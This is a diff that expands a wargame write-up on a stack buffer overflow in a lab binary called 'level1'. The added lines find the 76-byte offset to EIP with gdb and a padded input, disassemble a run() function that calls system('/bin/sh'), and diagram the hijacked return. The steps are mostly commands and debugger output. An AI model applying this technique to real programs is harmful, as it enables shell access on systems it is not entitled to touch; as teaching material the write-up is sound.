@@ -32,7 +32,7 @@ By replacing the saved `EIP` with the address of the code block designed to exec
 
 The `.rodata` section of the ELF binary should be examined to identify strings that may indicate hidden functionality, system calls, or shell execution paths.
 
-Example command:
+Used command:
 
 ```bash
 objdump -s -j .rodata ./level1
@@ -60,17 +60,64 @@ This offset may be calculated through:
 - disassembly analysis
 - debugger inspection
 
+With `gdb` we need to run
+
+```bash
+gdb ./level1
+```
+
+and inside the debugger
+
+```bash
+run <<< python -c 'print("A"*80 + "BBBB")'
+```
+
+where 80 is an arbitraty number. The aim is to see when the buffer overflows. So we can start with a lower number here and slowly raise it until we reached the buffer size. 
+
+When after executing the command 
+
+```bash
+info registers
+```
+
+the value `eip            0xb7e45400	0xb7e45400 <__libc_start_main+32>` is visible, the buffer was not yet overwritten. With the multiple `A`'s with 4 times `B` in the input we want to see something like 
+
+```bash
+ebp            0x41414141	0x41414141
+[...]
+eip            0x42424242	0x42424242
+```
+
+`41` indicates the `A`'s and `42` the `B`'s of the input. The buffer has a length of 72 bytes, the ebp of 4 bytes and the eip also of 4 bytes.
+
 For this binary, the offset to the instruction pointer is determined to be:
 
 ```text
 76 bytes
 ```
+This will overwrite the buffer and ebp. Our next goal is now to identify the address that we want to overwrite eip with.
 
 ---
 
 ## Step 2 – Identify the Target Execution Address
 
 The memory address of the function or instruction sequence responsible for executing `/bin/sh` must be identified through binary analysis.
+
+```bash
+objdump -d .rodata level1 
+```
+
+gives us all functions. On closer look the `run` function seems to store all necessary information:
+
+```bash
+08048444 <run>:
+[...]
+ 8048472:	c7 04 24 84 85 04 08 	movl   $0x8048584,(%esp)
+ 8048479:	e8 e2 fe ff ff       	call   8048360 <system@plt>
+ 804847e:	c9                   	leave  
+ 804847f:	c3                   	ret 
+```
+We can see that the under Step 1 identyfied `/bin/sh` string is passed to a system call, which will then spawn a shell. So we need to redirect our eip to this function.
 
 The target address for this executable is:
 
@@ -139,6 +186,36 @@ Example payload execution:
 | AAAAAAAAAAAAAAAA... |
 | Overwritten EBP     |
 | 0x08048444          |
+```
+
+### Program Execution Before Overflow
+
+```text
+main()
+  -> gets()
+  -> return from gets
+  -> leave
+  -> ret
+  -> program exits
+```
+
+### Program Execution After Overflow
+
+```text
+main()
+  -> gets()
+  -> return from gets
+  -> leave
+  -> ret
+  -> jumps to 0x08048444 (run)
+
+run()
+  -> executes
+  -> pushes 0x8048584 (address of "/bin/sh")
+  -> calls system()
+
+system()
+  -> /bin/sh starts
 ```
 
 ---
